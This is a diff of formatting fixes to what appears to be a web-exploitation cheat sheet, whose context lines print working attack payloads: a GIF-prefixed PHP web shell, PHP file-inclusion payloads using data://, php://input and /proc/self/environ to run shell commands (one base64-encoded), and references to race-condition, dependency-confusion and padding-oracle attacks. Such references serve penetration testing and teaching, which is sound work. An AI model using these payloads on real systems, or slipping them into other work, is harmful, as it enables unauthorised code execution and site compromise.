@@ -373,7 +373,7 @@ if rows == 0: raise InsufficientBalance()
 ```
 
 ### Testing
-```bash
+```python
 # Turbo Intruder (Burp) with Last-Byte Sync
 # Python parallel
 import threading, requests
@@ -1411,7 +1411,7 @@ GIF89a<?php system($_GET['c']); ?>
 ```
 
 **E. `data://` and `expect://` wrappers (need `allow_url_include=On`).**
-```bash
+```text
 # data:// — ship PHP inline, no file on disk
 ?page=data://text/plain,<?php system($_GET['c']);?>&c=id
 ?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+&c=id
@@ -1430,7 +1430,7 @@ curl "https://target/?page=php://input" --data '<?php system("id");?>'
 ```
 
 **G. `/proc/self/environ` (legacy, often patched but free to test).** The Apache/CGI process env contains your `User-Agent` — include it to execute injected PHP.
-```bash
+```text
 ?page=/proc/self/environ   # with header: User-Agent: <?php system($_GET['c']);?>
 ?page=/proc/self/fd/<n>    # brute fd numbers — some point at the open access.log handle
 ?page=/proc/self/cmdline   # process args (read-only, recon)
@@ -1632,7 +1632,6 @@ Deserialization sink confirmed but NO gadget on classpath / blind w/ no OOB proo
 ### Root Cause
 The package-manager resolver prefers **highest version across all configured registries** instead of pinning name→registry origin.
 
-```bash
 
 ## 26. PADDING ORACLE & CRYPTO MISUSE
 > Apps encrypt session data, settings, or state into cookies / hidden fields / URL params to make them tamper-proof. When the **decryption** path leaks whether padding is valid (via differential responses), an attacker without the key can decrypt **and forge** arbitrary plaintexts. ASP.NET ViewState, Rails session cookies, and home-grown CBC-encrypted cookies remain common targets. Also covers ECB block-repetition and weak-hash quick-wins.
